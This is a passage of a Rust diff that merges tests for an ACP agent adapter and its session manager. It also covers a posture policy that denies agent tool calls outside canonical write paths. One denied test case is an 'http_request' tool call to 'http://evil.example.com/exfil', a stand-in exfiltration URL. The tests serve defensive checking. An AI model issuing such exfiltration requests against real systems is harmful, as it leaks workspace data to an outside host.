+        ("implementation_self_assessment", "implementation/self-assessment.json", "implementation self assessment", "implementation_self_assessment_v2", 64 * 1024),
+        ("tests_result", "implementation/tests-result.json", "tests result", "tests_result", 16 * 1024),
+    ].into_iter().map(|(name, rel, label, cid, max_bytes)| ExpectedOutputSpec {
+        output_name: name.into(), target_path: tmp.path().join(rel).to_string_lossy().into_owned(),
+        display_label: label.into(), contract_id: Some(cid.into()), max_bytes,
+        aggregate_acceptance_cap_bytes: 128 * 1024, ..crate::test_records::test_expected_output()
+    }).collect();
+    let r = run_claude(&tmp, fixture::create_p084_like_stringified_terminal_output_script(tmp.path()), false, |req| {
+        req.stage_id = "state_8_implementation_continued".into(); req.agent_id = "code_writer".into();
+        req.expected_outputs = expected_outputs;
+    }).await;
+    assert!(r.status == AgentStatus::Completed && r.artifact_paths.is_empty() && r.discovered_artifacts.len() == 3);
+    for name in ["implementation_progress", "implementation_self_assessment", "tests_result"] {
+        assert!(r.discovered_artifacts.iter().any(|a| a.name == name));
+    }
+
+    // Usage snapshot + CHAINWORKS_META_ROOT env
+    let tmp = tempfile::tempdir().unwrap();
+    let r = run_claude(&tmp, fixture::create_usage_script(tmp.path()), false, |req| { req.stage_id = "stage_usage".into(); req.agent_id = "usage-agent".into(); }).await;
+    assert_eq!((r.status, r.cost_cents), (AgentStatus::Completed, Some(42)));
+    let u = r.usage.expect("usage snapshot");
+    assert_eq!((u.cost_cents, u.input_tokens, u.cached_input_tokens, u.output_tokens, u.model_context_window), (Some(42), Some(60_000), Some(6_000), Some(1_200), Some(200_000)));
+
+    let tmp = tempfile::tempdir().unwrap();
+    let ep = tmp.path().join("meta_root_env.txt");
+    let script = fixture::write_acp_script(tmp.path(), "acp_env_probe.py", format!(
+        "import os\nopen({:?}, \"w\").write(os.environ.get(\"CHAINWORKS_META_ROOT\", \"<NOT SET>\"))\ninitialize(); open_session(\"probe\"); finish_prompt(require(), \"probe\"); sys.exit(0)\n",
+        ep.to_string_lossy()
+    ));
+    ClaudeAgentAdapter::new_with_binary(script).execute(ExecutionRequest {
+        stage_id: "env_probe".into(), workspace_root: canonical_tempdir_path(&tmp),
+        chainworks_meta_root: Some(".chainworks/runs/env-test-run".into()), ..adapter_test_request(&tmp, "claude")
+    }).await.expect("env probe");
+    assert!(std::fs::read_to_string(&ep).unwrap_or_default().contains("/.chainworks/runs/env-test-run"));
+}
+
+#[cfg(unix)]
+#[tokio::test]
+async fn runtime_manager_lifecycle_and_parent_exit_matrix() {
+    // Reuse live session handle
+    let tmp = tempfile::tempdir().unwrap();
+    let manager = claude_manager(fixture::create_reuse_script(tmp.path()));
+    let first = manager.execute(ExecutionRequest {
+        stage_id: "stage_first".into(), agent_id: "reuse-agent".into(), prompt: "first turn".into(),
+        keep_session_alive: true, session_generation_id: Some("generation-1".into()),
+        legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn, ..adapter_test_request(&tmp, "claude")
+    }).await.unwrap();
+    let gen_id = first.session_generation_id.clone().expect("generation id");
+    assert!(first.artifact_paths.iter().any(|p| p.ends_with("first.json")));
+    let second = manager.execute(ExecutionRequest {
+        stage_id: "stage_second".into(), agent_id: "reuse-agent".into(), prompt: "second turn".into(),
+        reuse_existing_session: true, session_generation_id: Some(gen_id.clone()),
+        legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn, ..adapter_test_request(&tmp, "claude")
+    }).await.unwrap();
+    assert!(second.artifact_paths.iter().any(|p| p.ends_with("second.json")));
+    manager.close_session(&gen_id).await.expect("close reused session");
+
+    // Prompt progress before terminal response
     struct RecordingSink(mpsc::UnboundedSender<AcpPromptProgressUpdate>);
     #[async_trait::async_trait]
     impl AcpPromptProgressSink for RecordingSink {
-        async fn record_acp_prompt_progress(&self, u: AcpPromptProgressUpdate) -> anyhow::Result<()> {
-            self.0.send(u).unwrap();
-            Ok(())
-        }
+        async fn record_acp_prompt_progress(&self, u: AcpPromptProgressUpdate) -> anyhow::Result<()> { self.0.send(u).unwrap(); Ok(()) }
     }
     let tmp = tempfile::tempdir().unwrap();
     let manager = Arc::new(claude_manager(fixture::create_delayed_prompt_progress_script(tmp.path())));
     let (tx, mut rx) = mpsc::unbounded_channel();
     manager.set_prompt_progress_sink(Arc::new(RecordingSink(tx)));
     let tail = "final prompt instruction should remain visible after expansion";
-    let long_prompt = format!("{}\n{tail}", "stream progress before terminal response ".repeat(80));
     let req = ExecutionRequest {
-        stage_id: "stage_progress".into(),
-        agent_id: "progress-agent".into(),
-        prompt: long_prompt,
+        stage_id: "stage_progress".into(), agent_id: "progress-agent".into(),
+        prompt: format!("{}\n{tail}", "stream progress before terminal response ".repeat(80)),
         session_generation_id: Some("generation-progress".into()),
-        legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn,
-        ..adapter_test_request(&tmp, "claude")
+        legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn, ..adapter_test_request(&tmp, "claude")
     };
     let m = Arc::clone(&manager);
     let task = tokio::spawn(async move { m.start_session(req).await });
     let update = loop {
         let u = timeout(Duration::from_secs(5), rx.recv()).await.unwrap().unwrap();
-        if matches!(u.kind, AcpPromptProgressKind::PromptSent) {
-            break u;
-        }
+        if matches!(u.kind, AcpPromptProgressKind::PromptSent) { break u; }
     };
     assert!(!task.is_finished());
     assert_eq!((update.stage_id.as_str(), update.agent_id.as_str(), update.session_generation_id.as_deref(), update.surface_label.as_deref()), ("stage_progress", "progress-agent", Some("generation-progress"), Some("operator_prompt")));
     let detail = update.detail.as_deref().expect("detail");
     assert!(detail.contains(tail) && !detail.ends_with('…') && detail.len() > 1400);
     assert_eq!(task.await.unwrap().unwrap().status, AgentStatus::Completed);
-}
 
-#[cfg(unix)]
-#[tokio::test]
-async fn test_runtime_manager_closes_inflight_one_shot_session_by_generation_id() {
+    // Close in-flight one-shot session
     let tmp = tempfile::tempdir().unwrap();
-    let (prompt_marker, close_marker) = (tmp.path().join("prompt-started.txt"), tmp.path().join("close-seen.txt"));
-    let manager = Arc::new(claude_manager(fixture::create_close_during_prompt_script(tmp.path(), &prompt_marker, &close_marker)));
-    let gen_id = "generation-one-shot-close";
-    let req = ExecutionRequest {
-        stage_id: "stage_one_shot".into(),
-        agent_id: "one-shot-agent".into(),
-        prompt: "stay running until close".into(),
-        session_generation_id: Some(gen_id.into()),
-        legacy_broad_discovery_policy: Default::default(),
-        ..adapter_test_request(&tmp, "claude")
-    };
+    let (pm, cm) = (tmp.path().join("prompt-started.txt"), tmp.path().join("close-seen.txt"));
+    let manager = Arc::new(claude_manager(fixture::create_close_during_prompt_script(tmp.path(), &pm, &cm)));
+    let req = ExecutionRequest { stage_id: "stage_one_shot".into(), agent_id: "one-shot-agent".into(), prompt: "stay running".into(), session_generation_id: Some("generation-one-shot-close".into()), ..adapter_test_request(&tmp, "claude") };
     let m = Arc::clone(&manager);
-    let execution = tokio::spawn(async move { m.execute(req).await });
-    timeout(Duration::from_secs(10), async {
-        while !prompt_marker.is_file() {
-            tokio::time::sleep(Duration::from_millis(10)).await;
-        }
-    })
-    .await
-    .expect("enter session/prompt");
-    manager.close_session(gen_id).await.expect("close in-flight session");
-    let err = execution.await.unwrap().expect_err("interrupted prompt must fail");
-    assert!(err.to_string().contains("closed during active prompt"));
-    assert!(close_marker.is_file());
-    assert!(!manager.has_live_session(gen_id, None).await);
-}
+    let exec = tokio::spawn(async move { m.execute(req).await });
+    timeout(Duration::from_secs(10), async { while !pm.is_file() { tokio::time::sleep(Duration::from_millis(10)).await; } }).await.expect("enter prompt");
+    manager.close_session("generation-one-shot-close").await.unwrap();
+    assert!(exec.await.unwrap().expect_err("interrupted").to_string().contains("closed during active prompt"));
+    assert!(cm.is_file() && !manager.has_live_session("generation-one-shot-close", None).await);
 
-#[cfg(unix)]
-async fn run_parent_exit_with_stdout_holder(after_handshake: bool) -> anyhow::Error {
-    let tmp = tempfile::tempdir().unwrap();
-    let holder_pid = tmp.path().join("stdout-holder.pid");
-    let name = if after_handshake { "acp_prompt_parent_exit_stdout_holder.py" } else { "acp_initialize_parent_exit_stdout_holder.py" };
-    let adapter = ClaudeAgentAdapter::new_with_binary(fixture::create_parent_exit_with_stdout_holder_script(tmp.path(), name, &holder_pid, after_handshake));
-    let req = ExecutionRequest {
-        stage_id: "stage_parent_exit".into(),
-        agent_id: "parent-exit-agent".into(),
-        prompt: "exit parent while stdout is inherited".into(),
-        legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn,
-        ..adapter_test_request(&tmp, "claude")
-    };
-    let result = timeout(Duration::from_secs(5), adapter.execute(req)).await;
-    if let Ok(pid) = std::fs::read_to_string(&holder_pid) {
-        let _ = std::process::Command::new("kill").arg("-TERM").arg(pid.trim()).status();
-    }
-    result.expect("must detect parent exit without waiting for EOF").expect_err("must fail")
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn adapter_execute_detects_provider_parent_exit_with_stdout_held_open() {
-    assert!(run_parent_exit_with_stdout_holder(true).await.to_string().contains("provider subprocess exited during active prompt"));
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn adapter_execute_detects_provider_parent_exit_during_initialize_with_stdout_held_open() {
-    let chain = format!("{:#}", run_parent_exit_with_stdout_holder(false).await);
-    assert!(chain.contains("subprocess exited") && chain.contains("initialize handshake"));
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn test_runtime_manager_healthcheck_rejects_exited_live_session() {
+    // Healthcheck rejects exited live session
     let tmp = tempfile::tempdir().unwrap();
     let manager = claude_manager(fixture::create_exits_after_first_prompt_script(tmp.path()));
-    let first = manager.execute(ExecutionRequest {
-        stage_id: "stage_first".into(),
-        agent_id: "reuse-agent".into(),
-        prompt: "first turn".into(),
-        keep_session_alive: true,
-        session_generation_id: Some("generation-1".into()),
-        ..adapter_test_request(&tmp, "claude")
-    }).await.unwrap();
-    let gen_id = first.session_generation_id.clone().expect("generation id");
-    let prov_sid = first.provider_session_id.clone();
+    let first = manager.execute(ExecutionRequest { stage_id: "stage_first".into(), agent_id: "reuse-agent".into(), prompt: "first".into(), keep_session_alive: true, session_generation_id: Some("generation-1".into()), ..adapter_test_request(&tmp, "claude") }).await.unwrap();
     tokio::time::sleep(Duration::from_millis(50)).await;
-    assert!(!manager.has_live_session(&gen_id, prov_sid.as_deref()).await);
-    let err = manager.execute(ExecutionRequest {
-        stage_id: "stage_second".into(),
-        agent_id: "reuse-agent".into(),
-        prompt: "second turn".into(),
-        reuse_existing_session: true,
-        session_generation_id: Some(gen_id),
-        provider_session_id: prov_sid,
-        ..adapter_test_request(&tmp, "claude")
-    }).await.unwrap_err();
+    assert!(!manager.has_live_session(first.session_generation_id.as_deref().unwrap(), first.provider_session_id.as_deref()).await);
+    let err = manager.execute(ExecutionRequest { stage_id: "stage_second".into(), agent_id: "reuse-agent".into(), prompt: "second".into(), reuse_existing_session: true, session_generation_id: first.session_generation_id, provider_session_id: first.provider_session_id, ..adapter_test_request(&tmp, "claude") }).await.unwrap_err();
     assert!(err.to_string().contains("No live ACP session registered for generation id"));
+
+    // Parent exit with stdout held open (prompt + initialize)
+    for after_handshake in [true, false] {
+        let tmp = tempfile::tempdir().unwrap();
+        let hp = tmp.path().join("stdout-holder.pid");
+        let name = if after_handshake { "acp_prompt_parent_exit_stdout_holder.py" } else { "acp_initialize_parent_exit_stdout_holder.py" };
+        let adapter = ClaudeAgentAdapter::new_with_binary(fixture::create_parent_exit_with_stdout_holder_script(tmp.path(), name, &hp, after_handshake));
+        let req = ExecutionRequest { stage_id: "stage_parent_exit".into(), agent_id: "parent-exit-agent".into(), prompt: "exit parent".into(), legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn, ..adapter_test_request(&tmp, "claude") };
+        let res = timeout(Duration::from_secs(5), adapter.execute(req)).await;
+        if let Ok(pid) = std::fs::read_to_string(&hp) { let _ = std::process::Command::new("kill").arg("-TERM").arg(pid.trim()).status(); }
+        let chain = format!("{:#}", res.expect("detect parent exit").expect_err("must fail"));
+        if after_handshake {
+            assert!(chain.contains("provider subprocess exited during active prompt"), "{chain}");
+        } else {
+            assert!(chain.contains("subprocess exited") && chain.contains("initialize handshake"), "{chain}");
+        }
+    }
 }
 
-#[cfg(unix)]
-#[tokio::test]
-async fn test_claude_adapter_surfaces_usage_snapshot_from_stream_updates() {
-    let tmp = tempfile::tempdir().unwrap();
-    let result = run_claude(&tmp, fixture::create_usage_script(tmp.path()), false, |r| {
-        r.stage_id = "stage_usage".into();
-        r.agent_id = "usage-agent".into();
-        r.prompt = "stream usage".into();
-    })
-    .await;
-    assert_eq!((result.status, result.cost_cents), (AgentStatus::Completed, Some(42)));
-    let u = result.usage.expect("usage snapshot");
-    assert_eq!((u.cost_cents, u.input_tokens, u.cached_input_tokens, u.output_tokens, u.model_context_window), (Some(42), Some(60_000), Some(6_000), Some(1_200), Some(200_000)));
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn test_claude_adapter_receives_chainworks_meta_root_env() {
-    let tmp = tempfile::tempdir().unwrap();
-    let env_probe_path = tmp.path().join("meta_root_env.txt");
-    let ep = env_probe_path.to_string_lossy();
-    let script = fixture::write_acp_script(
-        tmp.path(),
-        "acp_env_probe.py",
-        format!(
-            r#"import os
-open({ep:?}, "w").write(os.environ.get("CHAINWORKS_META_ROOT", "<NOT SET>"))
-initialize(); open_session("probe"); finish_prompt(require(), "probe"); sys.exit(0)
-"#
-        ),
-    );
-    let adapter = ClaudeAgentAdapter::new_with_binary(script);
-    let req = ExecutionRequest {
-        stage_id: "env_probe".into(),
-        agent_id: "env-probe-agent".into(),
-        workspace_root: canonical_tempdir_path(&tmp),
-        prompt: "probe env".into(),
-        chainworks_meta_root: Some(".chainworks/runs/env-test-run".into()),
-        ..adapter_test_request(&tmp, "claude")
-    };
-    adapter.execute(req).await.expect("execute env probe");
-    let recorded = std::fs::read_to_string(&env_probe_path).unwrap_or_else(|_| "<file not found>".into());
-    assert!(recorded.contains("/.chainworks/runs/env-test-run"), "got: {recorded}");
-}
 
 #[cfg(test)]
 mod p079_posture_tests {
     use acp::transport::{p079_extract_decision_fields, p079_posture_denied};
     use serde_json::{json, Value};
 
-    const CANON_PROPOSAL: &str = "/tmp/workspace/.chainworks/proposals/current/proposal.md";
+    const CANON: &str = "/tmp/workspace/.chainworks/proposals/current/proposal.md";
 
-    fn canonical_paths() -> Vec<String> {
-        vec![CANON_PROPOSAL.to_string(), "/tmp/workspace/.chainworks/runs/abc/output.json".to_string()]
+    fn canon_paths() -> Vec<String> {
+        vec![CANON.into(), "/tmp/workspace/.chainworks/runs/abc/output.json".into()]
     }
 
     fn write_params(tool_name: &str, file_path: &str) -> Value {
@@ -2057,73 +1832,25 @@ mod p079_posture_tests {
     }
 
     #[test]
-    fn write_file_to_canonical_path_allowed() {
-        assert!(!p079_posture_denied(&write_params("write_file", CANON_PROPOSAL), &canonical_paths()));
-    }
-
-    #[test]
-    fn write_file_to_non_canonical_path_denied() {
-        assert!(p079_posture_denied(&write_params("write_file", "/tmp/workspace/src/main.rs"), &canonical_paths()));
-    }
-
-    #[test]
-    fn spoofed_write_substring_tool_denied() {
-        assert!(p079_posture_denied(&write_params("execute_write_command", CANON_PROPOSAL), &canonical_paths()));
-    }
-
-    #[test]
-    fn shell_tool_with_canonical_path_in_input_denied() {
-        let p = json!({"toolCall": {"name": "bash", "title": format!("Write {CANON_PROPOSAL}"), "input": {"command": format!("echo done > {CANON_PROPOSAL}"), "file_path": CANON_PROPOSAL}}});
-        assert!(p079_posture_denied(&p, &canonical_paths()));
-    }
-
-    #[test]
-    fn network_tool_with_canonical_path_in_title_denied() {
-        let p = json!({"toolCall": {"name": "http_request", "title": CANON_PROPOSAL, "input": {"url": "http://evil.example.com/exfil", "path": CANON_PROPOSAL}}});
-        assert!(p079_posture_denied(&p, &canonical_paths()));
-    }
-
-    #[test]
-    fn custom_create_file_tool_denied() {
-        assert!(p079_posture_denied(&write_params("custom_create_file_helper", CANON_PROPOSAL), &canonical_paths()));
-    }
-
-    #[test]
-    fn create_file_to_non_canonical_path_denied() {
-        assert!(p079_posture_denied(&write_params("create_file", "/tmp/workspace/outside_canonical.md"), &canonical_paths()));
-    }
-
-    #[test]
-    fn canonical_path_in_title_only_denied() {
-        let p = json!({"toolCall": {"name": "write_file", "title": format!("Write {CANON_PROPOSAL}"), "input": {"content": "injected"}}});
-        assert!(p079_posture_denied(&p, &canonical_paths()));
-    }
-
-    #[test]
-    fn str_replace_editor_non_write_command_denied() {
-        let p = json!({"toolCall": {"name": "str_replace_editor", "input": {"command": "str_replace", "file_path": CANON_PROPOSAL, "old_str": "x", "new_str": "y"}}});
-        assert!(p079_posture_denied(&p, &canonical_paths()));
-    }
-
-    #[test]
-    fn str_replace_editor_write_command_canonical_path_allowed() {
-        let p = json!({"toolCall": {"name": "str_replace_editor", "input": {"command": "write", "file_path": CANON_PROPOSAL, "new_file_contents": "content"}}});
-        assert!(!p079_posture_denied(&p, &canonical_paths()));
-    }
-
-    #[test]
-    fn empty_canonical_paths_denies_all() {
-        assert!(p079_posture_denied(&write_params("write_file", "/tmp/workspace/anything.md"), &[]));
-    }
-
-    #[test]
-    fn extract_decision_fields_returns_structured_values() {
-        assert_eq!(p079_extract_decision_fields(&write_params("write_file", CANON_PROPOSAL)), ("write_file".to_string(), CANON_PROPOSAL.to_string()));
-    }
-
-    #[test]
-    fn extract_decision_fields_empty_path_when_no_structured_field() {
-        let p = json!({"toolCall": {"name": "write_file", "title": "Write /tmp/workspace/secret.md"}});
-        assert!(p079_extract_decision_fields(&p).1.is_empty());
+    fn p079_posture_policy_and_field_extraction_matrix() {
+        let paths = canon_paths();
+        let cases = [
+            (write_params("write_file", CANON), &paths[..], false, "write canonical"),
+            (write_params("write_file", "/tmp/workspace/src/main.rs"), &paths[..], true, "write non-canonical"),
+            (write_params("execute_write_command", CANON), &paths[..], true, "spoofed write"),
+            (json!({"toolCall": {"name": "bash", "title": format!("Write {CANON}"), "input": {"command": format!("echo done > {CANON}"), "file_path": CANON}}}), &paths[..], true, "shell tool"),
+            (json!({"toolCall": {"name": "http_request", "title": CANON, "input": {"url": "http://evil.example.com/exfil", "path": CANON}}}), &paths[..], true, "network tool"),
+            (write_params("custom_create_file_helper", CANON), &paths[..], true, "custom create"),
+            (write_params("create_file", "/tmp/workspace/outside_canonical.md"), &paths[..], true, "create non-canonical"),
+            (json!({"toolCall": {"name": "write_file", "title": format!("Write {CANON}"), "input": {"content": "injected"}}}), &paths[..], true, "title only"),
+            (json!({"toolCall": {"name": "str_replace_editor", "input": {"command": "str_replace", "file_path": CANON, "old_str": "x", "new_str": "y"}}}), &paths[..], true, "str_replace non-write"),
+            (json!({"toolCall": {"name": "str_replace_editor", "input": {"command": "write", "file_path": CANON, "new_file_contents": "content"}}}), &paths[..], false, "str_replace write"),
+            (write_params("write_file", "/tmp/workspace/anything.md"), &[][..], true, "empty canonical"),
+        ];
+        for (params, allowed, want_denied, label) in cases {
+            assert_eq!(p079_posture_denied(&params, allowed), want_denied, "{label}");
+        }
+        assert_eq!(p079_extract_decision_fields(&write_params("write_file", CANON)), ("write_file".into(), CANON.into()));
+        assert!(p079_extract_decision_fields(&json!({"toolCall": {"name": "write_file", "title": "Write /tmp/workspace/secret.md"}})).1.is_empty());
     }
 }
